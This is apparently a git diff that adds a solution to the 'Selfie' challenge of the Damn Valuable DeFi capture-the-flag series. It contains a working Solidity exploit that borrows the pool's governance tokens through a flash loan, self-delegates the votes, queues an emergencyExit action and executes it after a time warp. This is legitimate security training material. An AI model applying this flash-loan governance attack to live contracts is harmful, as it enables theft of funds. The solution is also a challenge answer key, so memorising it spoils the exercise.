@@ -6,6 +6,8 @@ import {Test, console} from "forge-std/Test.sol";
 import {DamnValuableVotes} from "../../src/DamnValuableVotes.sol";
 import {SimpleGovernance} from "../../src/selfie/SimpleGovernance.sol";
 import {SelfiePool} from "../../src/selfie/SelfiePool.sol";
+import {IERC3156FlashBorrower} from "@openzeppelin/contracts/interfaces/IERC3156FlashBorrower.sol";
+import {ERC20} from "@openzeppelin/contracts/token/ERC20/ERC20.sol";
 
 contract SelfieChallenge is Test {
     address deployer = makeAddr("deployer");
@@ -62,7 +64,10 @@ contract SelfieChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_selfie() public checkSolvedByPlayer {
-        
+        Attack a = new Attack(pool, recovery);
+        pool.flashLoan(IERC3156FlashBorrower(a), address(token), token.balanceOf(address(pool)), "");
+        vm.warp(block.timestamp + 3 days);
+        pool.governance().executeAction(1);
     }
 
     /**
@@ -72,5 +77,27 @@ contract SelfieChallenge is Test {
         // Player has taken all tokens from the pool
         assertEq(token.balanceOf(address(pool)), 0, "Pool still has tokens");
         assertEq(token.balanceOf(recovery), TOKENS_IN_POOL, "Not enough tokens in recovery account");
+    }
+}
+
+contract Attack is IERC3156FlashBorrower {
+    bytes32 private constant CALLBACK_SUCCESS = keccak256("ERC3156FlashBorrower.onFlashLoan");
+    SelfiePool pool;
+    address recovery;
+
+    constructor(SelfiePool _pool, address _recovery) {
+        pool = _pool;
+        recovery = _recovery;
+    }
+
+    function onFlashLoan(address initiator, address token, uint256 amount, uint256 fee, bytes calldata data)
+        public
+        returns (bytes32)
+    {
+        require(ERC20(token).balanceOf(address(this)) > 1e6 ether);
+        DamnValuableVotes(token).delegate(address(this));
+        pool.governance().queueAction(address(pool), 0, abi.encodeWithSignature("emergencyExit(address)", recovery));
+        (token).call(abi.encodeWithSignature("approve(address,uint256)", address(pool), type(uint256).max));
+        return CALLBACK_SUCCESS;
     }
 }
